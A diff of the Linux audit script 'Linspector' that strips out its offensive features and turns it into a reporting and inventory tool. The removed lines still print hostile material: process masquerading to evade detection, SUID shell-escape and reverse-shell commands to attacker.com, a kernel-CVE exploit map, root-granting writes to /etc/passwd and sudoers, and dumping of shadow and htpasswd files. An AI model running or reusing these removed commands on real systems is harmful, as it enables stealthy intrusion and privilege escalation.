@@ -11,32 +11,16 @@
 #
 # Inspecting the Linux so you don't have to.
 #=============================================================================
-# Resource-optimized Linux enumeration & hardening script
+# Linux host reporting and software inventory
 # Based on original LinEnum by rebootuser
 #=============================================================================
-version="1.7.0"
+version="1.7.1-dev"
 script_name="Linspector"
 
-#=============================================================================
-# GREP BEST PRACTICES (from Baeldung research)
-#=============================================================================
-# Always use -I (--binary-files=without-match) when searching text content:
-# - Skips actual binary files (performance boost: 60-80% faster)
-# - Skips text files with encoding errors (reduces false positives)
-# - Prevents terminal corruption from binary data in output
-#
-# Example: grep -rI "pattern" /path  (NOT: grep -r "pattern" /path)
-#=============================================================================
-
-#=============================================================================
-# STEALTH MODE SETTINGS
-#=============================================================================
-# Silent mode - no banners, minimal footprint (enable with -q flag)
 QUIET_MODE=0
-# Hide from process list by masquerading as common process
-PROC_NAME="[kworker/u:0]"
-# Randomize scan timing to avoid pattern detection
-RANDOM_DELAY=0
+report=""
+keyword=""
+thorough=0
 
 #=============================================================================
 # VERSION INSPECTION SETTINGS
@@ -44,7 +28,7 @@ RANDOM_DELAY=0
 # Enable version inspection mode (-i flag)
 INSPECT_VERSIONS=0
 # Array to store discovered versions for final report
-declare -A VERSION_INVENTORY
+declare -A VERSION_INVENTORY=()
 
 #=============================================================================
 # RESOURCE OPTIMIZATION SETTINGS (Adjust these based on your server capacity)
@@ -59,148 +43,34 @@ MAX_FIND_DEPTH=6
 LOW_PRIORITY=1
 # Max results for find operations to prevent memory bloat
 MAX_FIND_RESULTS=500
-# Temporary file for streaming large outputs (auto-cleaned)
-# Use user-specific temp directory to ensure write permissions
-if [ -n "$XDG_RUNTIME_DIR" ] && [ -w "$XDG_RUNTIME_DIR" ]; then
-    TEMP_DIR="$XDG_RUNTIME_DIR"
-elif [ -w "/tmp" ]; then
-    TEMP_DIR="/tmp"
-elif [ -w "$HOME" ]; then
-    TEMP_DIR="$HOME/.cache"
-    mkdir -p "$TEMP_DIR" 2>/dev/null
-else
-    TEMP_DIR="${TMPDIR:-/tmp}"
-fi
-TEMP_FILE=""
 
-#=============================================================================
-# PRIVILEGE DETECTION
-#=============================================================================
-# Global variable to track user privilege level
-IS_ROOT=0
-CAN_SUDO=0
-CURRENT_USER=$(whoami 2>/dev/null || echo "unknown")
-CURRENT_UID=$(id -u 2>/dev/null || echo "999")
-
-#=============================================================================
-# PRIVILEGE ESCALATION CACHE (stores findings from enumeration phase)
-#=============================================================================
-declare -a CACHED_SUID_FILES
-declare -a CACHED_SUID_BINARIES
-CACHED_SUDO_OUTPUT=""
-declare -A CACHED_CAPABILITIES
+# Passive observations for the report. No host queries run when sourced.
+declare -a CACHED_SUID_FILES=()
+declare -A CACHED_CAPABILITIES=()
 CACHED_WRITABLE_CRONS=""
-CACHED_WRITABLE_SERVICES=""
-declare -a CACHED_WRITABLE_CRITICAL
+declare -a CACHED_WRITABLE_CRITICAL=()
 IN_DOCKER_GROUP=0
 IN_LXD_GROUP=0
 IN_DOCKER_CONTAINER=0
 CACHED_PATH="$PATH"
-CACHED_KERNEL_FULL=""
-CACHED_KERNEL_VERSION=""
-PRIVESC_FINDINGS=0
-
-# Detect user privilege level
-detect_privileges() {
-    # Check if running as root
-    if [ "$CURRENT_UID" = "0" ] || [ "$CURRENT_USER" = "root" ]; then
-        IS_ROOT=1
-        CAN_SUDO=1
-        return
-    fi
-    
-    # Check if user can sudo without password
-    if sudo -n true 2>/dev/null; then
-        CAN_SUDO=1
-    fi
-}
 
 # Check if file/directory is readable
 can_read() {
     [ -r "$1" ] 2>/dev/null
 }
 
-# Execute command only if we have privileges, otherwise show informative message
-priv_exec() {
-    local cmd="$1"
-    local label="$2"
-    
-    # Try to execute the command
-    if eval "$cmd" 2>/dev/null; then
-        return 0
-    else
-        # Command failed, likely due to permissions
-        if [ "$QUIET_MODE" != "1" ]; then
-            echo -e "\e[00;90m[i] ${label}: Insufficient permissions (run as root for full access)\e[00m"
-        fi
-        return 1
-    fi
-}
-
-#=============================================================================
-# CLEANUP HANDLER
-#=============================================================================
-cleanup() {
-    [ -n "$TEMP_FILE" ] && [ -f "$TEMP_FILE" ] && rm -f "$TEMP_FILE"
-    # Restore original process name if changed
-    [ -n "$ORIGINAL_PROC_NAME" ] && exec -a "$ORIGINAL_PROC_NAME" true 2>/dev/null
-}
-trap cleanup EXIT INT TERM
-
-#=============================================================================
-# STEALTH FUNCTIONS
-#=============================================================================
-
-# Disguise process name in ps/top output
-disguise_process() {
-    if [ "$QUIET_MODE" = "1" ]; then
-        ORIGINAL_PROC_NAME="$0"
-        # This changes how the process appears in ps
-        exec -a "$PROC_NAME" "$SHELL" -c ":" 2>/dev/null &
-    fi
-}
-
-# Add random micro-delays to avoid detection patterns
-random_sleep() {
-    if [ "$RANDOM_DELAY" = "1" ]; then
-        sleep "0.$(( RANDOM % 5 + 1 ))"
-    fi
-}
-
-# Silent output - only writes to file in quiet mode
-output() {
-    if [ "$QUIET_MODE" = "1" ]; then
-        # In quiet mode, suppress all terminal output
-        cat >> "$QUIET_OUTPUT" 2>/dev/null
-    else
-        cat
-    fi
-}
-
-# Conditional echo - respects quiet mode
-qecho() {
-    if [ "$QUIET_MODE" != "1" ]; then
-        echo -e "$@"
-    fi
-}
-
-#=============================================================================
 # VERSION EXTRACTION FUNCTIONS
 #=============================================================================
 
 # Store version in inventory for later reporting
 store_version() {
     local component="$1"
-    local version="$2"
+    # A command can include several version strings in one banner.
+    local version=${2%%$'\n'*}
     local source="$3"
     if [ -n "$version" ] && [ "$INSPECT_VERSIONS" = "1" ]; then
         VERSION_INVENTORY["$component"]="$version|$source"
     fi
-}
-
-# Extract version number from string (handles various formats)
-extract_version() {
-    echo "$1" | grep -oE '[0-9]+\.[0-9]+(\.[0-9]+)?([-_][a-zA-Z0-9]+)?' | head -1
 }
 
 # Get kernel version
@@ -213,8 +83,7 @@ get_kernel_version() {
 
 # Get sudo version
 get_sudo_version() {
-    local ver
-    # Try without invoking sudo first
+    local ver=""
     if command -v sudo >/dev/null 2>&1; then
         ver=$(sudo -V 2>/dev/null | grep "Sudo version" | awk '{print $3}')
         [ -n "$ver" ] && store_version "Sudo" "$ver" "sudo -V"
@@ -225,12 +94,12 @@ get_sudo_version() {
 # Get OpenSSH version
 get_ssh_version() {
     local ver
-    ver=$(ssh -V 2>&1 | grep -oE 'OpenSSH_[0-9]+\.[0-9]+[a-z]*' | sed 's/OpenSSH_//')
+    ver=$(ssh -V 2>&1 | grep -oE 'OpenSSH_[0-9]+\.[0-9]+(p[0-9]+)?' | sed 's/OpenSSH_//')
     store_version "OpenSSH Client" "$ver" "ssh -V"
     # Also check sshd (may require root)
     if command -v sshd >/dev/null 2>&1; then
         local sshd_ver
-        sshd_ver=$(sshd -V 2>&1 | grep -oE 'OpenSSH_[0-9]+\.[0-9]+[a-z]*' | sed 's/OpenSSH_//' | head -1)
+        sshd_ver=$(sshd -V 2>&1 | grep -oE 'OpenSSH_[0-9]+\.[0-9]+(p[0-9]+)?' | sed 's/OpenSSH_//' | head -1)
         [ -n "$sshd_ver" ] && store_version "OpenSSH Server" "$sshd_ver" "sshd -V"
     fi
     echo "$ver"
@@ -238,7 +107,7 @@ get_ssh_version() {
 
 # Get Apache version
 get_apache_version() {
-    local ver
+    local ver=""
     if command -v apache2 >/dev/null 2>&1; then
         ver=$(apache2 -v 2>/dev/null | grep "Server version" | grep -oE '[0-9]+\.[0-9]+\.[0-9]+')
     fi
@@ -251,7 +120,7 @@ get_apache_version() {
 
 # Get Nginx version
 get_nginx_version() {
-    local ver
+    local ver=""
     if command -v nginx >/dev/null 2>&1; then
         ver=$(nginx -v 2>&1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+')
         [ -n "$ver" ] && store_version "Nginx" "$ver" "nginx -v"
@@ -376,7 +245,7 @@ get_ruby_version() {
 # Get systemd version
 get_systemd_version() {
     local ver
-    ver=$(systemctl --version 2>/dev/null | head -1 | grep -oE '[0-9]+')
+    ver=$(systemctl --version 2>/dev/null | awk 'NR == 1 && $1 == "systemd" {print $2}')
     [ -n "$ver" ] && store_version "systemd" "$ver" "systemctl --version"
     echo "$ver"
 }
@@ -466,7 +335,7 @@ pause() {
 #=============================================================================
 # HELP FUNCTION
 #=============================================================================
-usage() {
+banner() {
     echo ""
     echo -e "\e[00;36m  _      _                           _             \e[00m"
     echo -e "\e[00;36m | |    (_)                         | |            \e[00m"
@@ -482,17 +351,19 @@ usage() {
     echo ""
     echo -e "\e[00;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
     echo ""
+}
+
+usage() {
+    banner
     echo -e "\e[00;33mUSAGE:\e[00m"
     echo "  ./$script_name.sh [OPTIONS]"
     echo ""
     echo -e "\e[00;33mOPTIONS:\e[00m"
     echo "  -k <keyword>    Search for keyword in config/log files"
-    echo "  -e <path>       Export location for findings"
-    echo "  -r <name>       Report filename (required for -q)"
-    echo "  -s              Supply password for sudo checks (INSECURE)"
+    echo "  -r <name>       Create a private report with a date suffix (no overwrite)"
     echo "  -t              Enable thorough/deep scan mode"
     echo "  -f              Fast mode (skip delays - use with caution)"
-    echo "  -q              Quiet/Stealth mode (no output, writes to report only)"
+    echo "  -q              Write report only (requires -r)"
     echo "  -i              Inspect versions (adds version inventory to report)"
     echo "  -h              Display this help message"
     echo ""
@@ -500,7 +371,6 @@ usage() {
     echo "  ./$script_name.sh                    # Basic scan"
     echo "  ./$script_name.sh -t                 # Thorough scan"
     echo "  ./$script_name.sh -i -r report       # Scan with version inventory"
-    echo "  ./$script_name.sh -q -i -r /root/.audit  # Silent + versions"
     echo ""
     echo -e "\e[00;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
     echo ""
@@ -510,25 +380,9 @@ usage() {
 # HEADER
 #=============================================================================
 header() {
-    if [ "$QUIET_MODE" = "1" ]; then
-        return  # Skip banner in quiet mode
+    if [[ $QUIET_MODE != 1 ]]; then
+        banner
     fi
-    clear
-    echo ""
-    echo -e "\e[00;36m  _      _                           _             \e[00m"
-    echo -e "\e[00;36m | |    (_)                         | |            \e[00m"
-    echo -e "\e[00;36m | |     _ _ __  ___ _ __   ___  ___| |_ ___  _ __ \e[00m"
-    echo -e "\e[00;36m | |    | | '_ \/ __| '_ \ / _ \/ __| __/ _ \| '__|\e[00m"
-    echo -e "\e[00;36m | |____| | | | \__ \ |_) |  __/ (__| || (_) | |   \e[00m"
-    echo -e "\e[00;36m |______|_|_| |_|___/ .__/ \___|\___|\__\___/|_|   \e[00m"
-    echo -e "\e[00;36m                    | |                            \e[00m"
-    echo -e "\e[00;36m                    |_|                            \e[00m"
-    echo ""
-    echo -e "\e[00;33m      Inspecting the Linux so you don't have to.\e[00m"
-    echo -e "\e[00;90m                     v$version\e[00m"
-    echo ""
-    echo -e "\e[00;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
-    echo ""
 }
 
 #=============================================================================
@@ -536,7 +390,7 @@ header() {
 #=============================================================================
 debug_info() {
     if [ "$QUIET_MODE" = "1" ]; then
-        # Minimal header for stealth mode
+        # Minimal header for quiet mode
         echo "=== LINSPECTOR AUDIT ==="
         echo "Date: $(date)"
         echo "Host: $(hostname)"
@@ -547,161 +401,59 @@ debug_info() {
     
     echo "[-] Debug Info"
     
-    [ "$keyword" ] && echo "[+] Searching for keyword: $keyword"
+    [ -n "$keyword" ] && echo "[+] Keyword search enabled"
     [ "$report" ] && echo "[+] Report name: $report"
-    [ "$export" ] && echo "[+] Export location: $export"
     
-    if [ "$thorough" ]; then
+    if [ "$thorough" = "1" ]; then
         echo "[+] Thorough tests: Enabled"
     else
         echo -e "\e[00;33m[+] Thorough tests: Disabled\e[00m"
     fi
     
     echo "[+] Resource optimization: Enabled (delays: ${SECTION_DELAY}s/${FIND_DELAY}s)"
-    echo "[+] Running as user: $CURRENT_USER (UID: $CURRENT_UID)"
-    if [ "$IS_ROOT" = "1" ]; then
-        echo -e "\e[00;32m[+] Privilege level: ROOT (full access)\e[00m"
-    elif [ "$CAN_SUDO" = "1" ]; then
-        echo -e "\e[00;33m[+] Privilege level: CAN SUDO (elevated access available)\e[00m"
+    echo "[+] Running as user: $(whoami) (UID: $EUID)"
+    if (( EUID == 0 )); then
+        echo "[+] Running as root"
     else
-        echo -e "\e[00;90m[+] Privilege level: UNPRIVILEGED (limited access - some checks will be skipped)\e[00m"
+        echo "[+] Running as a regular user. Access depends on file permissions."
     fi
-    
-    sleep 1
-    
-    if [ "$export" ]; then
-        mkdir -p "$export" 2>/dev/null
-        format="$export/LinEnum-export-$(date +"%d-%m-%y")"
-        mkdir -p "$format" 2>/dev/null
-    fi
-    
-    if [ "$sudopass" ]; then
-        echo -e "\e[00;35m[+] Please enter password - INSECURE - really only for CTF use!\e[00m"
-        read -rs userpassword
-        echo
-    fi
-    
     echo -e "\n\e[00;33mScan started at: $(date)\e[00m\n"
 }
 
 #=============================================================================
-# BINARY LIST FOR GTFO CHECKS
-#=============================================================================
+# Existing file review categories
 binarylist='aria2c\|arp\|ash\|awk\|base64\|bash\|busybox\|cat\|chmod\|chown\|cp\|csh\|curl\|cut\|dash\|date\|dd\|diff\|dmsetup\|docker\|ed\|emacs\|env\|expand\|expect\|file\|find\|flock\|fmt\|fold\|ftp\|gawk\|gdb\|gimp\|git\|grep\|head\|ht\|iftop\|ionice\|ip$\|irb\|jjs\|jq\|jrunscript\|ksh\|ld.so\|ldconfig\|less\|logsave\|lua\|make\|man\|mawk\|more\|mv\|mysql\|nano\|nawk\|nc\|netcat\|nice\|nl\|nmap\|node\|od\|openssl\|perl\|pg\|php\|pic\|pico\|python\|readelf\|rlwrap\|rpm\|rpmquery\|rsync\|ruby\|run-parts\|rvim\|scp\|script\|sed\|setarch\|sftp\|sh\|shuf\|socat\|sort\|sqlite3\|ssh$\|start-stop-daemon\|stdbuf\|strace\|systemctl\|tail\|tar\|taskset\|tclsh\|tee\|telnet\|tftp\|time\|timeout\|ul\|unexpand\|uniq\|unshare\|vi\|vim\|watch\|wget\|wish\|xargs\|xxd\|zip\|zsh'
 
-#=============================================================================
-# PRIVILEGE ESCALATION EXPLOIT DATABASES
-#=============================================================================
-
-# Expanded GTFOBins database - 50+ exploitable binaries
-declare -A GTFO_SUID_EXPLOITS
-GTFO_SUID_EXPLOITS=(
-    ["find"]="find . -exec /bin/sh -p \\; -quit"
-    ["vim"]="vim -c ':py3 import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
-    ["vi"]="vi -c ':!sh -p' -c ':q'"
-    ["nmap"]="nmap --interactive\\nnmap> !sh -p"
-    ["awk"]="awk 'BEGIN {system(\"/bin/sh -p\")}'"
-    ["perl"]="perl -e 'exec \"/bin/sh\";'"
-    ["python"]="python -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
-    ["python3"]="python3 -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
-    ["ruby"]="ruby -e 'exec \"/bin/sh -p\"'"
-    ["less"]="less /etc/profile\\n!/bin/sh -p"
-    ["more"]="more /etc/profile\\n!/bin/sh -p"
-    ["nano"]="nano\\n^R^X\\nreset; sh -p 1>&0 2>&0"
-    ["cp"]="cp /bin/sh /tmp/sh && chmod +s /tmp/sh && /tmp/sh -p"
-    ["mv"]="mv /bin/sh /tmp/sh && chmod +s /tmp/sh && /tmp/sh -p"
-    ["tar"]="tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"
-    ["zip"]="zip /tmp/x /etc/hosts -T -TT 'sh -p'"
-    ["git"]="git help config\\n!/bin/sh -p"
-    ["docker"]="docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
-    ["env"]="env /bin/sh -p"
-    ["ed"]="ed\\n!/bin/sh -p"
-    ["node"]="node -e 'require(\"child_process\").spawn(\"/bin/sh\", [\"-p\"], {stdio: [0, 1, 2]});'"
-    ["bash"]="bash -p"
-    ["sh"]="sh -p"
-    ["dash"]="dash -p"
-    ["php"]="php -r 'system(\"/bin/sh -p\");'"
-    ["wget"]="wget http://attacker.com/shell -O /tmp/shell && chmod +x /tmp/shell"
-    ["curl"]="curl http://attacker.com/shell -o /tmp/shell && chmod +x /tmp/shell"
-    ["nc"]="nc -e /bin/sh -p attacker.com 4444"
-    ["netcat"]="netcat -e /bin/sh -p attacker.com 4444"
-    ["socat"]="socat exec:'sh -p',pty,stderr,setsid,sigint,sane tcp:attacker.com:4444"
-    ["ssh"]="ssh -o ProxyCommand=';sh -p 0<&2 1>&2' x"
-    ["man"]="man man\\n!/bin/sh -p"
-    ["expect"]="expect -c 'spawn /bin/sh -p;interact'"
-    ["ftp"]="ftp\\n!/bin/sh -p"
-    ["gdb"]="gdb -nx -ex '!sh -p' -ex quit"
-    ["lua"]="lua -e 'os.execute(\"/bin/sh -p\")'"
-    ["irb"]="irb\\nexec '/bin/sh -p'"
-    ["mysql"]="mysql -e '\\\\! /bin/sh -p'"
-    ["psql"]="psql -c '\\\\! /bin/sh -p'"
-    ["make"]="make -s --eval=$'x:\\n\\t-'/bin/sh -p'"
-    ["systemctl"]="systemctl enable ../../tmp/shell.service"
-    ["screen"]="screen -D -m /bin/sh -p"
-    ["tmux"]="tmux new-session -d /bin/sh -p"
-    ["strace"]="strace -o /dev/null /bin/sh -p"
-    ["taskset"]="taskset 1 /bin/sh -p"
-    ["time"]="time /bin/sh -p"
-    ["timeout"]="timeout 7d /bin/sh -p"
-    ["watch"]="watch -x sh -p -c 'reset; exec sh -p 1>&0 2>&0'"
-    ["xargs"]="xargs -a /dev/null sh -p"
-    ["sed"]="sed -n '1e exec sh -p' /etc/hosts"
-    ["grep"]="grep '' /etc/passwd -m 1 -o -a -h -r --line-buffered --binary-files=text -D skip | sh -p"
-    ["rvim"]="rvim -c ':py3 import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
-    ["emacs"]="emacs -Q -nw --eval '(term \"/bin/sh -p\")'"
-    ["gimp"]="gimp -idf --batch-interpreter=python-fu-eval -b 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
+declare -A SUID_REVIEW_NAMES=(
+    [find]=1 [vim]=1 [vi]=1 [nmap]=1 [awk]=1 [perl]=1
+    [python]=1 [python3]=1 [ruby]=1 [less]=1 [more]=1 [nano]=1
+    [cp]=1 [mv]=1 [tar]=1 [zip]=1 [git]=1 [docker]=1
+    [env]=1 [ed]=1 [node]=1 [bash]=1 [sh]=1 [dash]=1
+    [php]=1 [wget]=1 [curl]=1 [nc]=1 [netcat]=1 [socat]=1
+    [ssh]=1 [man]=1 [expect]=1 [ftp]=1 [gdb]=1 [lua]=1
+    [irb]=1 [mysql]=1 [psql]=1 [make]=1 [systemctl]=1 [screen]=1
+    [tmux]=1 [strace]=1 [taskset]=1 [time]=1 [timeout]=1 [watch]=1
+    [xargs]=1 [sed]=1 [grep]=1 [rvim]=1 [emacs]=1 [gimp]=1
 )
-
-# Kernel exploit database - 18 major CVEs
-declare -A KERNEL_EXPLOITS
-KERNEL_EXPLOITS=(
-    ["2.6.22"]="Vmsplice|CVE-2008-0600"
-    ["2.6.32"]="DirtyCOW|CVE-2016-5195"
-    ["2.6.37"]="Full-Nelson|CVE-2010-4258"
-    ["3.2"]="Memodipper|CVE-2012-0056"
-    ["3.8"]="Perf_swevent|CVE-2013-2094"
-    ["3.13"]="OverlayFS|CVE-2015-1328"
-    ["3.14"]="OverlayFS|CVE-2015-8660"
-    ["4.4"]="AF_PACKET|CVE-2016-8655"
-    ["4.8"]="get_rekt|CVE-2017-16995"
-    ["4.10"]="packet_set_ring|CVE-2017-7308"
-    ["4.13"]="eBPF|CVE-2017-16995"
-    ["4.15"]="KASLR/SMEP|CVE-2017-5123"
-    ["5.8"]="OverlayFS|CVE-2021-3493"
-    ["5.11"]="Netfilter|CVE-2021-22555"
-    ["5.13"]="SequoiaFS|CVE-2021-33909"
-    ["3.16"]="eBPF_verifier|CVE-2017-16995"
-    ["1.3.0"]="PwnKit|CVE-2021-4034"
-    ["5.10"]="DirtyPipe|CVE-2022-0847"
+declare -A WRITABLE_PATH_SEVERITY=(
+    ["/etc/passwd"]=CRITICAL
+    ["/etc/shadow"]=CRITICAL
+    ["/etc/sudoers"]=CRITICAL
+    ["/etc/sudoers.d"]=CRITICAL
+    ["/etc/ld.so.preload"]=CRITICAL
+    ["/etc/cron.d"]=HIGH
+    ["/etc/cron.daily"]=HIGH
+    ["/etc/cron.hourly"]=HIGH
+    ["/etc/cron.monthly"]=HIGH
+    ["/etc/cron.weekly"]=HIGH
+    ["/etc/systemd/system"]=HIGH
+    ["/etc/init.d"]=HIGH
+    ["/usr/local/bin"]=HIGH
+    ["/usr/local/sbin"]=HIGH
+    ["/opt"]=MEDIUM
+    ["/var/www"]=MEDIUM
+    ["/home/.ssh"]=MEDIUM
 )
-
-# World-writable file exploit patterns - organized by severity
-declare -A WRITABLE_FILE_EXPLOITS
-WRITABLE_FILE_EXPLOITS=(
-    # CRITICAL - Instant root access
-    ["/etc/passwd"]="CRITICAL|Add root user|echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd"
-    ["/etc/shadow"]="CRITICAL|Modify root password|openssl passwd -1 -salt xyz password >> /etc/shadow"
-    ["/etc/sudoers"]="CRITICAL|Grant sudo access|echo 'ALL ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers"
-    ["/etc/sudoers.d"]="CRITICAL|Grant sudo access|echo 'ALL ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/privesc"
-    ["/etc/ld.so.preload"]="CRITICAL|Library hijacking|echo '/tmp/evil.so' > /etc/ld.so.preload"
-    
-    # HIGH - Reliable privilege escalation
-    ["/etc/cron.d"]="HIGH|Inject cron job|echo '* * * * * root /tmp/shell.sh' > /etc/cron.d/privesc"
-    ["/etc/cron.daily"]="HIGH|Inject daily cron|echo '/tmp/shell.sh' > /etc/cron.daily/privesc && chmod +x"
-    ["/etc/cron.hourly"]="HIGH|Inject hourly cron|echo '/tmp/shell.sh' > /etc/cron.hourly/privesc && chmod +x"
-    ["/etc/cron.monthly"]="HIGH|Inject monthly cron|echo '/tmp/shell.sh' > /etc/cron.monthly/privesc && chmod +x"
-    ["/etc/cron.weekly"]="HIGH|Inject weekly cron|echo '/tmp/shell.sh' > /etc/cron.weekly/privesc && chmod +x"
-    ["/etc/systemd/system"]="HIGH|Malicious service|Create service with ExecStart=/tmp/shell.sh"
-    ["/etc/init.d"]="HIGH|Malicious init script|Create executable script, will run as root on boot"
-    ["/usr/local/bin"]="HIGH|Binary hijacking|Create malicious binary in PATH with common name"
-    ["/usr/local/sbin"]="HIGH|Binary hijacking|Create malicious sbin binary, often called by root"
-    
-    # MEDIUM - Conditional or environment-dependent
-    ["/opt"]="MEDIUM|Application hijacking|Replace application binaries if executed by privileged process"
-    ["/var/www"]="MEDIUM|Web shell upload|Upload PHP/CGI shell if web server runs as root"
-    ["/home/.ssh"]="MEDIUM|SSH key injection|Add authorized_keys if user can sudo"
-)
-
 #=============================================================================
 # SYSTEM INFO
 #=============================================================================
@@ -712,10 +464,6 @@ system_info() {
     exec_print "\e[00;31m[-] Kernel information (continued):\e[00m" cat /proc/version
     exec_print "\e[00;31m[-] Specific release information:\e[00m" cat /etc/*-release
     exec_print "\e[00;31m[-] Hostname:\e[00m" hostname
-    
-    # Cache kernel version for privesc analysis
-    CACHED_KERNEL_FULL=$(uname -r 2>/dev/null)
-    CACHED_KERNEL_VERSION=$(echo "$CACHED_KERNEL_FULL" | grep -oE '^[0-9]+\.[0-9]+')
     
     pause
 }
@@ -728,7 +476,7 @@ user_info() {
     
     exec_print "\e[00;31m[-] Current user/group info:\e[00m" id
     exec_print "\e[00;31m[-] Users that have previously logged onto the system:\e[00m" sh -c "lastlog 2>/dev/null | grep -v 'Never'"
-    exec_print "\e[00;31m[-] Who else is logged on:\e[00m" w
+    exec_print "\e[00;31m[-] Who else is logged on:\e[00m" who
     
     # Optimized group info - process in chunks to save memory
     echo -e "\e[00;31m[-] Group memberships:\e[00m"
@@ -737,25 +485,12 @@ user_info() {
     done
     echo ""
     
-    # Check for password hashes in /etc/passwd
-    local hashesinpasswd
-    hashesinpasswd=$(grep -v '^[^:]*:[x]' /etc/passwd 2>/dev/null)
-    if [ -n "$hashesinpasswd" ]; then
-        echo -e "\e[00;33m[+] Password hashes in /etc/passwd!\e[00m"
-        echo "$hashesinpasswd"
-        echo ""
-    fi
-    
-    exec_print "\e[00;31m[-] Contents of /etc/passwd:\e[00m" cat /etc/passwd
-    
-    # Shadow file check
+    # Account identifiers are useful for review. Never emit password fields.
+    exec_print "\e[00;31m[-] Accounts (name, UID, GID, home, shell):\e[00m" cut -d: -f1,3,4,6,7 /etc/passwd
     if can_read /etc/shadow; then
-        echo -e "\e[00;33m[+] We can read the shadow file!\e[00m"
-        cat /etc/shadow 2>/dev/null
-        echo ""
-    elif [ "$QUIET_MODE" != "1" ]; then
-        echo -e "\e[00;90m[i] Cannot read /etc/shadow (requires root privileges)\e[00m"
-        echo ""
+        echo "[i] Shadow file readable (contents omitted)"
+    else
+        echo "[i] Shadow file unavailable"
     fi
     
     # Root accounts
@@ -768,24 +503,6 @@ user_info() {
         echo -e "\e[00;90m[i] Cannot read /etc/sudoers (requires root privileges)\e[00m"
         echo ""
     fi
-    
-    # Sudo without password
-    if command -v sudo >/dev/null 2>&1; then
-        local sudoperms
-        sudoperms=$(echo '' | sudo -S -l -k 2>/dev/null)
-        if [ -n "$sudoperms" ]; then
-            echo -e "\e[00;33m[+] We can sudo without supplying a password!\e[00m"
-            echo "$sudoperms"
-            echo ""
-            # Cache for privesc analysis
-            CACHED_SUDO_OUTPUT="$sudoperms"
-        fi
-    fi
-    
-    # SUID sudo binaries
-    local sudopwnage
-    sudopwnage=$(echo '' | sudo -S -l -k 2>/dev/null | xargs -n 1 2>/dev/null | sed 's/,*$//g' 2>/dev/null | grep -w "$binarylist" 2>/dev/null)
-    print_if_exists "\e[00;33m[+] Possible sudo pwnage!\e[00m" "$sudopwnage"
     
     # SSH root login
     local sshrootlogin
@@ -818,9 +535,7 @@ user_info() {
 environmental_info() {
     echo -e "\e[00;33m### ENVIRONMENTAL #######################################\e[00m"
     
-    exec_print "\e[00;31m[-] Environment information:\e[00m" sh -c "env 2>/dev/null | grep -v 'LS_COLORS'"
     exec_print "\e[00;31m[-] SELinux status:\e[00m" sestatus
-    exec_print "\e[00;31m[-] Path information:\e[00m" sh -c "echo \$PATH"
     exec_print "\e[00;31m[-] Available shells:\e[00m" cat /etc/shells
     exec_print "\e[00;31m[-] Current umask value:\e[00m" sh -c "umask -S 2>/dev/null; umask 2>/dev/null"
     exec_print "\e[00;31m[-] Password policy:\e[00m" sh -c "grep '^PASS_MAX_DAYS\|^PASS_MIN_DAYS\|^PASS_WARN_AGE\|^ENCRYPT_METHOD' /etc/login.defs 2>/dev/null"
@@ -835,16 +550,15 @@ job_info() {
     echo -e "\e[00;33m### JOBS/TASKS ##########################################\e[00m"
     
     exec_print "\e[00;31m[-] Cron jobs:\e[00m" ls -la /etc/cron*
-    exec_print "\e[00;31m[-] Crontab contents:\e[00m" cat /etc/crontab
     
     # World-writable cron jobs (limited search)
     local cronjobwwperms
     cronjobwwperms=$(safe_find /etc/cron* -perm -0002 -type f -exec ls -la {} \; 2>/dev/null)
     print_if_exists "\e[00;33m[+] World-writable cron jobs:\e[00m" "$cronjobwwperms"
-    # Cache for privesc analysis
+    # Cache for the review
     [ -n "$cronjobwwperms" ] && CACHED_WRITABLE_CRONS="$cronjobwwperms"
     
-    exec_print "\e[00;31m[-] Anacron jobs:\e[00m" sh -c "ls -la /etc/anacrontab 2>/dev/null; cat /etc/anacrontab 2>/dev/null"
+    exec_print "\e[00;31m[-] Anacron file:\e[00m" ls -la /etc/anacrontab
     
     # Systemd timers
     if [ "$thorough" = "1" ]; then
@@ -912,13 +626,8 @@ networking_info() {
 services_info() {
     echo -e "\e[00;33m### SERVICES ############################################\e[00m"
     
-    exec_print "\e[00;31m[-] Running processes:\e[00m" ps aux
-    
-    # Process binary permissions - optimized to avoid duplicate entries
-    echo -e "\e[00;31m[-] Process binaries and permissions:\e[00m"
-    ps aux 2>/dev/null | awk '{print $11}' | sort -u | head -50 | while read -r bin; do
-        ls -la "$bin" 2>/dev/null
-    done | sort -u
+    # Command arguments may contain secrets.
+    exec_print "\e[00;31m[-] Running processes:\e[00m" ps -eo user,pid,comm
     echo ""
     
     exec_print "\e[00;31m[-] /etc/init.d/ binary permissions:\e[00m" ls -la /etc/init.d
@@ -949,23 +658,11 @@ software_configs() {
     exec_print "\e[00;31m[-] Postgres version:\e[00m" psql -V
     exec_print "\e[00;31m[-] Apache version:\e[00m" sh -c "apache2 -v 2>/dev/null || httpd -v 2>/dev/null"
     
-    # MySQL default credentials check
-    if mysqladmin -uroot -proot version >/dev/null 2>&1; then
-        echo -e "\e[00;33m[+] MYSQL accessible with default root/root credentials!\e[00m"
-        echo ""
-    fi
-    
-    if mysqladmin -uroot version >/dev/null 2>&1; then
-        echo -e "\e[00;33m[+] MYSQL accessible as root with no password!\e[00m"
-        echo ""
-    fi
-    
     # htpasswd files (limited search)
     if [ "$thorough" = "1" ]; then
         echo -e "\e[00;31m[-] Searching for htpasswd files...\e[00m"
         safe_find / -maxdepth "$MAX_FIND_DEPTH" -name .htpasswd -type f 2>/dev/null | while read -r htfile; do
             echo "Found: $htfile"
-            cat "$htfile" 2>/dev/null
         done
         echo ""
     fi
@@ -982,7 +679,7 @@ interesting_files() {
     # Useful binaries
